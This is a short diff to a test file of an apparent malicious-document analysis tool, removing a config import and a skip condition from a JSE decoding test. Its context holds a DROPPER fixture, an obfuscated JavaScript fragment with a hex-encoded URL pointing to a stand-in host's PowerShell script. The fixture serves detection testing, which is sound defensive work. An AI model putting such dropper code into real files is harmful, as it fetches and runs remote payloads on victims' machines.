@@ -11,7 +11,6 @@ sys.path.insert(0, str(Path(__file__).resolve().parent.parent / "scripts"))
 
 import pdfkit as pk  # noqa: E402
 
-from docutracex.config import settings  # noqa: E402
 from docutracex.parsers import javascript, pdf  # noqa: E402
 
 DROPPER = """var _0x1a = ['\\x68\\x74\\x74\\x70\\x3a\\x2f\\x2f', 'evil.example/s.ps1'];
@@ -81,7 +80,6 @@ def test_collect_from_extracted_files(tmp_path: Path) -> None:
     assert kinds == ["hta", "jscript/js", "wsf-jscript"]
 
 
-@pytest.mark.skipif(not (settings.tools_dir / "didier" / "decode-vbe.py").is_file(), reason="decode-vbe not provisioned")
 def test_jse_is_decoded(tmp_path: Path) -> None:
     ex = tmp_path / "extracted"
     ex.mkdir()
